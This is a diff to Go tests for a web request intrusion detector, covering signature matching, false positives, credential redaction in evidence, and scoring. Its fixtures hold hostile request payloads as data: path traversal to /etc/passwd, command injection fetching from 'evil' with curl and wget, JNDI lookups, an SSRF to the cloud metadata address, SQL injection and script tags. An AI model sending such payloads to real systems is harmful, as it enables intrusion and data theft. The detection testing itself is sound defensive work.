@@ -42,6 +42,9 @@ func TestSignaturesMatchAttacks(t *testing.T) {
 		{"path_traversal", func(e *Event) { e.URI = "/static/../../etc/passwd" }},
 		{"path_traversal", func(e *Event) { e.Query = "file=..%2f..%2fetc%2fpasswd" }},
 		{"command_injection", func(e *Event) { e.Query = "host=1.1.1.1;cat /etc/hosts" }},
+		{"command_injection", func(e *Event) { e.Query = "host=1.1.1.1%3Bid" }},
+		{"command_injection", func(e *Event) { e.Query = "x=a%20%26%26%20curl%20http://evil/x" }},
+		{"command_injection", func(e *Event) { e.Query = "x=%zz|wget+-q+evil" }},
 		{"jndi", func(e *Event) { e.UserAgent = "${jndi:ldap://evil/a}" }},
 		{"jndi", func(e *Event) { e.RequestHeaders["x-api-version"] = "${${lower:j}ndi:rmi://x}" }},
 		{"ssrf", func(e *Event) { e.Query = "url=http://169.254.169.254/latest/meta-data" }},
@@ -72,6 +75,12 @@ func TestSignaturesIgnoreOrdinaryTraffic(t *testing.T) {
 		func(e *Event) { e.URI = "/assets/app.min.js"; e.Referer = "https://example.com/?a=1" },
 		func(e *Event) { e.Body = `{"name":"O'Brien","note":"and 1 more"}` },
 		func(e *Event) { e.RequestHeaders["cookie"] = "session=YWJjZA==; lang=en" },
+		func(e *Event) { e.Query = "page=1&id=5" },
+		func(e *Event) { e.Query = "fields=name|id|title" },
+		func(e *Event) { e.Query = "fields=name|id&page=2" },
+		func(e *Event) { e.Query = "s=x&cat=3&id=" },
+		func(e *Event) { e.RequestHeaders["cookie"] = "lang=en; id=123; cat=7" },
+		func(e *Event) { e.UserAgent = "Mozilla/5.0 (Linux; U; Android 8.1.0; id-ID; CPH1803)" },
 	} {
 		if got := d.Inspect(request(mod)).Findings; len(got) != 0 {
 			t.Errorf("false positive %q for %+v", rules(got), request(mod))
@@ -91,6 +100,40 @@ func TestEvidenceNeverHoldsCredentials(t *testing.T) {
 	got = d.Inspect(request(func(e *Event) { e.Query = "id=1+union+select+1" })).Findings
 	if got[0].Evidence == "" {
 		t.Fatal("other parameters keep an excerpt")
+	}
+}
+
+// The credential sits next to the payload, in places where the name of its
+// parameter is not the first thing in the value.
+func TestEvidenceLeavesOutNearbyCredentials(t *testing.T) {
+	for name, mod := range map[string]func(*Event){
+		"query":         func(e *Event) { e.Query = "q='+or+'1'='1&pass%77ord=SECRET" },
+		"broken escape": func(e *Event) { e.Query = "q='+or+'1'='1&x=%zz&pass%77ord=SECRET" },
+		"json":          func(e *Event) { e.Body = `{"x":"a=1","y":"' OR 1=1--","password":"SECRET"}` },
+		"referer":       func(e *Event) { e.Referer = "https://a.example/?q=<script>&token=SECRET" },
+		"header": func(e *Event) {
+			e.RequestHeaders["x-original-url"] = "/?q=<script>&token=SECRET"
+		},
+		"cookie": func(e *Event) { e.RequestHeaders["cookie"] = "sid=SECRET<script>" },
+	} {
+		res := NewDetector(0).Inspect(request(mod))
+		if len(res.Findings) == 0 {
+			t.Errorf("%s: nothing found", name)
+		}
+		for _, f := range res.Findings {
+			if strings.Contains(f.Evidence, "SECRET") {
+				t.Errorf("%s: evidence %q", name, f.Evidence)
+			}
+			if name != "cookie" && f.Evidence == "" {
+				t.Errorf("%s: the payload leaves no evidence", name)
+			}
+		}
+	}
+	// The event itself still holds what nginx sent: it is redacted later.
+	ev := request(func(e *Event) { e.Query = "q=<script>&token=SECRET" })
+	NewDetector(0).Inspect(ev)
+	if !strings.Contains(ev.Query, "SECRET") {
+		t.Error("detection changed the event")
 	}
 }
 
@@ -202,6 +245,57 @@ func TestOrdinaryTrafficDoesNotScore(t *testing.T) {
 				t.Fatalf("%s %s %d scored %v with %q", ev.Method, ev.URI, ev.Status, res.Score, rules(res.Findings))
 			}
 		}
+	}
+	// A WebDAV client is asked to sign in and looks for files that do not
+	// exist. Another unusual method that is refused is a probe.
+	for _, status := range []int{401, 404} {
+		ev := request(func(e *Event) { e.RemoteAddr, e.Method, e.Status = "203.0.113.12", "PROPFIND", status })
+		if res := d.Inspect(ev); res.Score != 0 {
+			t.Fatalf("PROPFIND answered %d scores %v", status, res.Score)
+		}
+	}
+	// Being asked to sign in is no failed login, nor is a deny list.
+	for i := range Thresholds.AuthFailures * 2 {
+		at := t0.Add(time.Duration(i) * time.Second / 2)
+		for _, ev := range []*Event{
+			request(func(e *Event) { e.RemoteAddr, e.Status, e.Time = "203.0.113.14", 401, at }),
+			request(func(e *Event) { e.RemoteAddr, e.Status, e.Time = "203.0.113.14", 403, at }),
+			// Anybody can send UDP in the name of somebody else.
+			request(func(e *Event) { e.RemoteAddr, e.Transport, e.URI, e.Time = "203.0.113.14", "UDP", "/.env", at }),
+		} {
+			if res := d.Inspect(ev); res.Score != 0 {
+				t.Fatalf("%d scores %v with %q", ev.Status, res.Score, rules(res.Findings))
+			}
+		}
+	}
+	// One request counts once, whatever it matches.
+	many := request(func(e *Event) {
+		e.RemoteAddr, e.Query = "203.0.113.15", "a=${jndi:x}&b=;cat /etc/passwd&c='or 1=1&d=<script"
+	})
+	if res := d.Inspect(many); len(res.Findings) < 3 || res.Score != SeverityCritical.Weight() {
+		t.Fatalf("one request scores %v with %q", res.Score, rules(res.Findings))
+	}
+	// A blocked editor keeps a page open that asks again and again, and a page
+	// on another site makes its visitor send payloads.
+	denied := request(func(e *Event) { e.RemoteAddr, e.URI, e.Status = "203.0.113.16", "/wp-admin/admin-ajax.php", 403 })
+	if res := d.Inspect(denied); res.Score != 0 {
+		t.Fatalf("a request nginx denied scores %v", res.Score)
+	}
+	var burst Result
+	for range 10 {
+		burst = d.Inspect(request(func(e *Event) { e.RemoteAddr, e.Query = "203.0.113.17", "a=${jndi:x}" }))
+	}
+	if burst.Score != maxMinuteScore {
+		t.Fatalf("a burst within a minute scores %v", burst.Score)
+	}
+	// Whoever reaches a PROXY protocol port can name another client.
+	forged := request(func(e *Event) { e.RemoteAddr, e.PeerAddr, e.Query = "203.0.113.18", "198.51.100.9", "a=${jndi:x}" })
+	if res := d.Inspect(forged); res.Score != 0 {
+		t.Fatalf("a forged address scores %v", res.Score)
+	}
+	trace := request(func(e *Event) { e.RemoteAddr, e.Method, e.Status = "203.0.113.13", "TRACE", 405 })
+	if res := d.Inspect(trace); res.Score != SeverityLow.Weight() {
+		t.Fatalf("a refused TRACE scores %v", res.Score)
 	}
 	probe := request(func(e *Event) { e.RemoteAddr, e.URI, e.Status = "203.0.113.10", "/wp-admin/", 404 })
 	if res := d.Inspect(probe); res.Score != SeverityLow.Weight() {
